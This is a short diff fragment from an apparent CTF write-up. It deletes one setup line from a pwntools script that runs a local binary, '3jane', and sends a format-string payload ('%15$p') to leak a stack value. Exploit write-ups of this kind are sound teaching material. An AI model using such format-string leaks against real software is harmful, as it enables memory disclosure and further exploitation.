@@ -109,7 +109,6 @@ Second step:
 ```python
 from pwn import *
 
-elf = context.binary = ELF('./3jane')
 p = process('./3jane')
 
 p.sendlineafter(b'Request ID: ', b'%15$p')
